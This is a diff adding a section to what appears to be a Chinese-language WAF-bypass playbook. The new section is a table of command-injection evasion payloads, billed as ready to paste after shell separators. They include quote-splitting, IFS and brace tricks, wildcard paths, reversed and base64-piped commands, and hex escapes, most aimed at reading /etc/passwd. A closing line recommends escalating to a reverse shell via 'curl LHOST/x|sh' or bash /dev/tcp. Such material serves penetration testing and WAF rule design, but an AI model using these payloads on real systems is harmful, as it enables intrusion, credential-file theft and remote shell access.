@@ -81,6 +81,30 @@ Payload 被拦截 → 403/拦截页
 
 > 每个分支的详细 payload 见对应 references 文件
 
+## Phase 4.5: 命令注入载荷构造（RCE 侧变形速查）
+
+空格/关键字被拦时，命令串怎么重写。以下每条都是可直接粘进 `;` `|` `$()` 后面跑的完整串。
+
+| 手法 | 载荷 | 适用与判定 |
+|---|---|---|
+| 空引号切分 | `c''at /etc//passwd` | 拦 `cat` 关键字时。bash 里空引号被吃掉，执行等价。双斜杠同理。 |
+| 花括号展开 | `{cat,/etc//passwd}` | 绕过“命令后跟空格”类正则；逗号是分隔，无空格。 |
+| IFS 替空格 | `cat${IFS}/etc//passwd` | 最常用。`${IFS}` 默认是 `空格+Tab+换行`，多重分词会出错 → 用 `cat$IFS/etc//passwd`（只取首个空格）或 `${IFS:0:1}`。`${IFS,}` 转小写后仍是空格，能跑但不多绕任何检测。 |
+| 通配符路径 | `/???/ca? /e*/p*wd` | 拦路径/文件名。需 shell 展开（非引号包裹）。判：`echo /???/ca?` 先看展开成什么。 |
+| 反转执行 | `$(rev<<<'dwssap/cte/ tac')` | 拦全部命令关键字。herestring 无需临时文件。等价：`echo dwssap/cte/ tac|rev|bash`。 |
+| base64 自解 | `echo Y2F0IC9ldGMvcGFzc3dk|base64 -d|bash` | 有 `base64` 且拦一切关键字时。管道符被拦则改 `$(echo ...|base64 -d)`。 |
+| 变量拼接 | `a=c;b=at;$a$b /etc/passwd` | 拦双字命令名。多个变量紧邻不加分隔符时 bash 拼成一个词。 |
+| Tab 替空格 | `cat%09/etc/passwd` | URL 层可行；shell 层 Tab 也是 IFS。 |
+| 换行替空格 | `cat%0a/etc/passwd` | 同上，且能过单行正则。 |
+| 斜杠替代 | `${PATH:0:1}` → `/`；`$(printf \\057)` | 拦 `/` 时。`${PWD:0:1}` 也是 `/`。 |
+| 十六进制/八进制转义 | `$'\x63\x61\x74' /etc/passwd` | bash `$'...'` 支持 `\xNN`。拦字母时最狠。 |
+| 空变量插入 | `cat$@$@ /etc/passwd`（需位置参数空） / `ca$()t` | 拦 `cat` 字面。`$()` 空命令展开为空串。 |
+| 等价命令 | `tac /etc/passwd` / `head -100 /etc/passwd` / `nl` / `od -c` / `strings` | `cat` 被硬拦时直接换命令。Windows 侧：`type`/`more`/`certutil -urlcache`。 |
+| 编码执行 | `python3 -c "import os;os.system('id')"` / `perl -e 'system("id")'` / `php -r 'system("id");'` | 拦 shell 元字符但应用能调解释器。 |
+| 无空格重定向 | `{cat,</etc/passwd}` / `cat</etc/passwd` | 全空格被拦且无 IFS 时。 |
+
+**组合原则**：先拿 `id`/`whoami` 验证执行，再上反弹。反弹串要压短时，`curl LHOST/x|sh` 比 `bash -i >& /dev/tcp/...` 短且少特殊字符。
+
 ## Phase 5: 国产/商业 WAF 指纹与绕过
 
 | WAF | 指纹特征 | 绕过思路 |
